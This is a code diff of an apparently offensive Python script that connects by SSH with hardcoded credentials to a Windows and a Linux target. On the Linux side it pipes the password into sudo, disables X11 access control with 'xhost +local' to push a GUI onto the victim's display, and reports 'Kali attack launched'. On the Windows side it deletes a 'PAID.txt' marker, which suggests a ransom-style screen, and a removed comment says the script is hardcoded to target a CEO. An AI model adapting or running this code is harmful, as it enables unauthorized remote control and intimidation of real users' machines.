@@ -30,8 +30,10 @@ def deploy_windows():
         clean_ssh = paramiko.SSHClient()
         clean_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
         clean_ssh.connect(TARGET_WIN, username=USERNAME, password=PASSWORD, timeout=10)
-        clean_ssh.exec_command('del C:\\Windows\\Temp\\PAID.txt')
+        stdin, stdout, stderr = clean_ssh.exec_command('del C:\\Windows\\Temp\\PAID.txt')
+        stdout.channel.recv_exit_status() 
         clean_ssh.close()
+        time.sleep(1)
     except Exception:
         pass
 
@@ -159,8 +161,6 @@ root.mainloop()
         sftp.close()
 
         print("[*] Bypassing X11 authorization via xhost...")
-        
-        # Hardcoded to CEO as requested
         cmd = f"echo '{PASSWORD}' | sudo -S env DISPLAY=:0 xhost +local:{USERNAME}"
         stdin, stdout, stderr = ssh.exec_command(cmd)
         stdout.channel.recv_exit_status() 
@@ -176,7 +176,7 @@ root.mainloop()
         ssh.exec_command(exec_cmd)
         
         print("[*] Holding connection open to let GUI initialize...")
-        time.sleep(3) # Wait for Tkinter to draw
+        time.sleep(3)
         
         print("[+] Kali attack launched.")
         ssh.close()
